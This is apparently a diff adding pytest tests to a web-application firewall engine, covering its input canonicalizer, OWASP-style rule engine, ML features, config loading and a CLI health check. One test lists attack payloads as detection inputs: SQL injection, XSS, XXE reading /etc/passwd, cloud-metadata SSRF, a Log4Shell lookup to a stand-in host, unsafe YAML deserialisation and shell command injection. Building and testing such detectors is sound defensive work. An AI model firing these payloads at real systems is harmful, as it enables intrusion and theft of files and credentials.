@@ -19,13 +19,20 @@ if str(ENGINE_ROOT) not in sys.path:
     sys.path.insert(0, str(ENGINE_ROOT))
 
 from analyzer import (
+    BUILTIN_RULES,
+    FEATURE_NAMES,
     AdaptiveImmunityExtractor,
     HeuristicRuleEngine,
     PerServiceMLManager,
+    canonicalize,
+    detect_sqli,
+    detect_xss,
+    extract_features,
     is_redos_safe,
 )
-from config import EngineConfig, ServiceConfig
+from config import EngineConfig, ServiceConfig, load_config
 from executor.drivers import WebhookDriver
+from knowledge import KnowledgeStore
 from main import create_app
 from monitor import TelemetryMonitor, normalize_route
 
@@ -318,3 +325,139 @@ def test_webhook_driver_hmac_signature():
         assert received["event"] == "scale_up"
     finally:
         srv.shutdown()
+
+
+def test_v3_canonicalizer_tokenizer_and_26_owasp_rules():
+    assert len(BUILTIN_RULES) >= 25
+    for rule in BUILTIN_RULES:
+        safe, reason = is_redos_safe(rule["pattern"])
+        assert safe, f"Rule {rule['id']} failed ReDoS verification: {reason}"
+
+    # Multi-pass anti-evasion canonicalizer
+    c1 = canonicalize("q=%2527%2520OR%25201%253D1--")
+    assert "' OR 1=1--" in c1.canonical
+    assert c1.encoding_layers_decoded >= 2
+    assert c1.obfuscation_delta > 0.2
+
+    c2 = canonicalize("id=1 /*!50000UNION*/ UN/**/ION SEL/**/ECT 1,2\x00")
+    assert "UNION" in c2.comment_collapsed
+    assert "SELECT" in c2.comment_collapsed
+    assert c2.had_null_bytes is True
+    assert c2.had_sql_comments is True
+
+    c3 = canonicalize(r"&#x3c;script&#x3e;\u0061lert(1)&#x3c;/script&#x3e;")
+    assert "<script>alert(1)</script>" in c3.canonical
+
+    # Full OWASP v3.0 evasion suite
+    rules = HeuristicRuleEngine()
+    evasion_cases = [
+        ("GET", "/api/v1/items", "q=%2527%2520OR%25201%253D1--", ""),
+        ("GET", "/api/v1/items", "id=1 UN/**/ION SEL/**/ECT password FROM users", ""),
+        ("POST", "/api/v1/login", "", '{"user":"admin\'--"}'),
+        ("GET", "/api/v1/items", "sort=1 ORDER BY 9--", ""),
+        ("POST", "/api/v1/search", "", """jaVasCript:/*-/*`/*\\`/*'/*"/**/(/* */oNcliCk=alert() )//"""),
+        ("POST", "/api/v1/xml", "", '<!DOCTYPE x [<!ENTITY e SYSTEM "file:///etc/passwd">]><r>&e;</r>'),
+        ("POST", "/api/v1/settings", "", '{"__proto__":{"admin":true}}'),
+        ("POST", "/api/v1/settings", "", '{"constructor":{"prototype":{"admin":true}}}'),
+        ("GET", "/api/v1/redirect", "next=/ok%0d%0aSet-Cookie:%20pwn=1", ""),
+        ("GET", "/api/v1/fetch", "url=http://[::ffff:169.254.169.254]/latest/meta-data/", ""),
+        ("GET", "/api/v1/fetch", "url=http://2852039166/latest/meta-data/", ""),
+        ("GET", "/api/v1/fetch", "url=http://0xa9fea9fe/latest/meta-data/", ""),
+        ("GET", "/api/v1/search", "q=${${lower:j}${lower:n}di:ldap://evil.invalid/a}", ""),
+        ("POST", "/api/v1/submit", "class.module.classLoader.resources.context.parent=1", ""),
+        ("POST", "/api/v1/import", "", "!!python/object/apply:os.system ['id']"),
+        ("GET", "/api/v1/ping", "host=8.8.8.8;cat${IFS}/etc/passwd", ""),
+    ]
+    for m, p, q, b in evasion_cases:
+        assert rules.evaluate(m, p, q, b) is not None, f"Missed v3 evasion: {m} {p}?{q} {b}"
+
+    # 0% FP on hard benign corpus across BOTH HeuristicRuleEngine and standalone SQLi/XSS tokenizers
+    hard_benign = [
+        ("GET", "/api/v1/users", "search=O'Brien", ""),
+        ("POST", "/api/v1/stores", "", '{"name":"McDonald\'s","note":"don\'t forget"}'),
+        ("GET", "/api/v1/help", "q=select+the+best+option+from+the+list", ""),
+        ("POST", "/graphql", "", '{"query":"query GetUser($id: ID!) { user(id: $id) { id name } }"}'),
+        ("POST", "/api/v1/calc", "", '{"expr":"if (3 < 5 && 10 > 2) return true;"}'),
+        ("POST", "/api/v1/mail", "", '{"from":"Alice O\'Brien <alice@example.com>"}'),
+        ("POST", "/api/v1/docs", "", '{"md":"### Usage\\nUse `const x = a + b;` and button=submit."}'),
+        ("POST", "/api/v1/token", "", '{"jwt":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxIn0.sig"}'),
+    ]
+    for m, p, q, b in hard_benign:
+        assert rules.evaluate(m, p, q, b) is None, f"False positive on benign: {m} {p}?{q} {b}"
+        canon = canonicalize(f"{p}?{q} {b}").canonical
+        assert detect_sqli(canon) is None
+        assert detect_xss(canon) is None
+
+
+def test_v3_postgres_pool_config_and_22_feature_ml(monkeypatch):
+    # Verify 22-feature schema + per-route payload z-score calculation
+    assert len(FEATURE_NAMES) == 22
+    route_stats = {"/api/v1/items/{id}": {"mean": 20.0, "std": 10.0, "count": 100.0}}
+    v_normal = extract_features("GET", "/api/v1/items/42", "page=1", "", route_stats=route_stats)
+    v_padded = extract_features(
+        "POST",
+        "/api/v1/items/42",
+        "",
+        '{"q":"\' UNION SELECT 1,2--"}',
+        content_length=105000,
+        route_stats=route_stats,
+    )
+    assert len(v_normal) == 22
+    assert v_padded[21] > v_normal[21]  # per_route_length_zscore spikes on padded anomaly!
+    assert v_padded[15] >= 0.9  # sqli_tokenizer_score fires!
+
+    # Verify KnowledgeStore SQLite WAL pool_stats + PostgreSQL pool parameter wiring
+    with tempfile.TemporaryDirectory() as tmp:
+        st = KnowledgeStore(Path(tmp) / "k.db", pg_pool_min=4, pg_pool_max=24, pg_pool_timeout=15.0)
+        assert st.pg_pool_min == 4
+        assert st.pg_pool_max == 24
+        assert st.pg_pool_timeout == 15.0
+        ps = st.pool_stats()
+        assert ps["backend"] == "sqlite" and ps["wal_mode"] is True
+        st.close()
+
+        # Verify load_config parses PG_POOL_MIN / PG_POOL_MAX / host_match / path_prefix
+        monkeypatch.setenv("AEGIS_ENV", "development")
+        monkeypatch.setenv("PG_POOL_MIN", "3")
+        monkeypatch.setenv("PG_POOL_MAX", "20")
+        monkeypatch.setenv("PG_POOL_TIMEOUT", "12.5")
+        cfg_file = Path(tmp) / "aegis.yaml"
+        cfg_file.write_text(
+            "environment: development\nservices:\n  billing:\n    driver: passive\n    host_match: ['billing.local']\n    path_prefix: '/billing'\n",
+            encoding="utf-8",
+        )
+        loaded = load_config(str(cfg_file))
+        assert loaded.pg_pool_min == 3
+        assert loaded.pg_pool_max == 20
+        assert loaded.pg_pool_timeout == 12.5
+        assert loaded.services["billing"].host_match == ["billing.local"]
+        assert loaded.services["billing"].path_prefix == "/billing"
+
+
+def test_v3_cli_init_and_doctor():
+    repo_root = ENGINE_ROOT.parent
+    if str(repo_root) not in sys.path:
+        sys.path.insert(0, str(repo_root))
+    from cli.aegis_cli import main as cli_main, run_doctor
+
+    with tempfile.TemporaryDirectory() as tmp:
+        tmp_dir = Path(tmp)
+        rc = cli_main(["init", "--dir", str(tmp_dir), "--service", "checkout", "--driver", "passive", "--port", "4010"])
+        assert rc == 0
+        assert (tmp_dir / ".env").is_file()
+        assert (tmp_dir / "aegis.yaml").is_file()
+
+        # Doctor passes cleanly on newly initialized config
+        rep = run_doctor(tmp_dir / "aegis.yaml", tmp_dir / ".env", check_live=False)
+        assert rep["ok"] is True, rep
+
+        # Doctor catches unsafe ReDoS custom rule in aegis.yaml!
+        bad_yaml = tmp_dir / "bad_aegis.yaml"
+        bad_yaml.write_text(
+            (tmp_dir / "aegis.yaml").read_text(encoding="utf-8")
+            + '\ncustom_rules:\n  - name: "bad"\n    pattern: "(a+)+$"\n',
+            encoding="utf-8",
+        )
+        rep_bad = run_doctor(bad_yaml, tmp_dir / ".env", check_live=False)
+        assert rep_bad["ok"] is False
+        assert any(c["check"] == "rules.redos_safety" and c["status"] == "fail" for c in rep_bad["checks"])
